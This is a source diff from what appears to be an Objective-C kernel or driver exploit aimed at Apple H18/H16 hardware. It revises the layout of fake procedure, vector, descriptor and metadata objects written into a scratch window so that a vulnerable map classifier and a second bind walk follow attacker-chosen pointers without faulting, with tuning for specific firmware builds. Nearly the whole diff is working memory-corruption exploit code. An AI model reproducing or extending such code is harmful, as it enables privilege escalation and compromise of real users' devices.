@@ -40,13 +40,17 @@ static const uint64_t kScratchAuxOffset = 0xc00ULL;
 static const uint64_t kReadAuxLinkOffset = 0x2748ULL;
 static const uint64_t kReadEnvelopeOffset = 0x2750ULL;
 // H18's native type-1 descriptors are required to reach the vulnerable map
-// classifier.  A second class-4 pair temporarily restores x19 from this tiny
-// scratch procedure, whose sole type-10 descriptor takes the no-output helper
-// path after the target has been cleared.  Keep it below the Duo read relay's
-// post-object link at +0x2710.
-static const uint64_t kZeroRedirectProcedureOffset = 0x2500ULL;
-static const uint64_t kZeroRedirectVectorOffset = 0x2620ULL;
+// classifier.  A second class-4 pair temporarily restores x19 from this
+// scratch procedure, whose type-10 descriptor takes the no-output helper
+// path after the target has been cleared.  H16 24A446 also walks a second
+// bind vector at procedure+0x160 and resolves descriptor+0x48->metadata
+// type +0x08.  Keep the complete object graph below the Duo read relay's
+// post-object link at +0x2710, with no aliases between procedure fields,
+// the vector, descriptor, or metadata.
+static const uint64_t kZeroRedirectProcedureOffset = 0x24c0ULL;
+static const uint64_t kZeroRedirectVectorOffset = 0x2630ULL;
 static const uint64_t kZeroRedirectDescriptorOffset = 0x2640ULL;
+static const uint64_t kZeroRedirectMetadataOffset = 0x26b8ULL;
 // Keep every long-lived exact-write object inside the profile's dedicated
 // 0x3000-byte writable scratch window.  On targets whose graphics trace ring
 // is live, the profile points at separately verified anonymous padding.
@@ -2356,6 +2360,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     uint64_t procedure = 0;
     uint64_t vector = 0;
     uint64_t descriptor = 0;
+    uint64_t metadata = 0;
     uint64_t scratchEnd = 0;
     if (__builtin_add_overflow(self.scratchAddress,
                                kZeroRedirectProcedureOffset, &procedure) ||
@@ -2363,11 +2368,15 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                kZeroRedirectVectorOffset, &vector) ||
         __builtin_add_overflow(self.scratchAddress,
                                kZeroRedirectDescriptorOffset, &descriptor) ||
+        __builtin_add_overflow(self.scratchAddress,
+                               kZeroRedirectMetadataOffset, &metadata) ||
         __builtin_add_overflow(self.scratchAddress, _profile->scratchSize,
                                &scratchEnd) ||
-        procedure + 0x110 > vector || vector + 8 > descriptor ||
-        descriptor + 0x78 > scratchEnd ||
-        descriptor + 0x78 > self.scratchAddress + 0x2710ULL) {
+        procedure + 0x170 != vector ||
+        vector + 2 * sizeof(uint64_t) != descriptor ||
+        descriptor + 0x78 != metadata ||
+        metadata + 0x58 != self.scratchAddress + 0x2710ULL ||
+        metadata + 0x58 > scratchEnd) {
         return [self fail:@"zero redirect exceeds pinned H18 scratch"
                          code:23 error:error];
     }
@@ -2380,19 +2389,33 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // populateAllIOBinds first snapshots and sorts the bind range at
         // +0xd0/+0xd8/+0xe0.  The redirected object lives in persistent
         // scratch rather than a freshly zeroed allocation, so publish an
-        // explicit empty range before the driver sees it.  Without this,
-        // 24A94425 followed a stale entry equal to `procedure`, then faulted
-        // at descriptor->name (+0x68).
+        // explicit empty range before the driver sees it.
         {procedure + 0xd0, vector},
         {procedure + 0xd8, vector},
         {procedure + 0xe0, vector},
         {procedure + 0x100, vector},
         {procedure + 0x108, vector + sizeof(uint64_t)},
         {procedure + 0x110, vector + sizeof(uint64_t)},
+        // 24A446 additionally validates procedure+0x160/+0x168.  Supply two
+        // slots (matching the exact carrier's bounded sentinel geometry), not
+        // an empty range: a nonzero count with an empty range reaches brk.
+        {procedure + 0x160, vector},
+        {procedure + 0x168, vector + 2 * sizeof(uint64_t)},
         {vector, descriptor},
-        // descriptor+0x32 is the 16-bit resource kind.  Type 10 maps to
-        // helper selector zero, which returns without storing through x4.
+        {vector + sizeof(uint64_t), descriptor},
+        // descriptor+0x32 selects the original no-output helper.  The second
+        // bind walk instead resolves descriptor+0x48 and metadata+0x08; type
+        // 10 selects its bounded skip path before any store-producing helper.
         {descriptor + 0x30, 10ULL << 16},
+        {descriptor + 0x38, 0},
+        {descriptor + 0x48, metadata},
+        {descriptor + 0x60, 0},
+        {descriptor + 0x70, 0},
+        {metadata + 0x08, 10},
+        {metadata + 0x48, 0},
+        {metadata + 0x50, 0},
+        // Publish the one-entry walk only after the complete graph is ready.
+        {procedure + 0xa0, 1},
     };
     const NSUInteger savedValueSlotMask = _maxWriteValueSlotMask;
     _maxWriteValueSlotMask = 1;
@@ -2411,8 +2434,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
     _zeroRedirectScratchReady = YES;
     [self emit:[NSString stringWithFormat:
-        @"H18_ZERO_REDIRECT READY procedure=%@ vector=%@ descriptor=%@",
-        Hex64(procedure), Hex64(vector), Hex64(descriptor)]];
+        @"H18_ZERO_REDIRECT READY procedure=%@ vector=%@ descriptor=%@ metadata=%@ second_bind=1 type=10",
+        Hex64(procedure), Hex64(vector), Hex64(descriptor), Hex64(metadata)]];
     return YES;
 }
 
